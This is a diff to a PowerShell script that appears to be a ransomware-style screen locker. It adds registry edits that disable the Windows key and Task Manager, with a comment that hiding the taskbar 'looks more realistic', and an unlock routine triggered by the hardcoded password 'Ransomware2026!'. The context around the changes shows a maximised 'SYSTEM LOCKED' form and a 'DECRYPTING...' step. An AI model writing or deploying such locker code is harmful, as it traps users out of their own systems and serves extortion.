@@ -25,6 +25,20 @@ try {
     Write-EventLog -LogName Application -Source $evtSrc -EventId 666 -EntryType Error -Message $logMsg
 } catch { }
 
+# --- KIOSK MODE: DISABLE WINDOWS KEYS & TASKBAR ---
+# This prevents the user from hitting the Windows key or opening Task Manager
+try {
+    $regPath = "HKCU:\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    if (-not (Test-Path $regPath)) { New-Item -Path $regPath -Force | Out-Null }
+    
+    # Disable Windows Key, Alt+Tab, and Task Manager
+    Set-ItemProperty -Path $regPath -Name "NoWinKeys" -Value 1 -Type DWord
+    Set-ItemProperty -Path $regPath -Name "DisableTaskMgr" -Value 1 -Type DWord
+    
+    # Hide the taskbar (optional, but looks more realistic)
+    Set-ItemProperty -Path $regPath -Name "NoTrayContextMenu" -Value 1 -Type DWord
+} catch { }
+
 $form = New-Object System.Windows.Forms.Form
 $form.Text = "SYSTEM LOCKED"
 $form.WindowState = [System.Windows.Forms.FormWindowState]::Maximized
@@ -129,6 +143,14 @@ $button.Add_Click({
         if ($txtPass.Text -eq "Ransomware2026!") {
             "PAID" | Out-File -FilePath "C:\Windows\Temp\PAID.txt" -Encoding ascii
             $timer.Stop()
+
+            # --- RESTORE KIOSK MODE (UNLOCK THE OS) ---
+            try {
+                $regPath = "HKCU:\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+                Remove-ItemProperty -Path $regPath -Name "NoWinKeys" -ErrorAction SilentlyContinue
+                Remove-ItemProperty -Path $regPath -Name "DisableTaskMgr" -ErrorAction SilentlyContinue
+                Remove-ItemProperty -Path $regPath -Name "NoTrayContextMenu" -ErrorAction SilentlyContinue
+            } catch { }
 
             $button.Enabled = $false
             $button.Text = "DECRYPTING..."
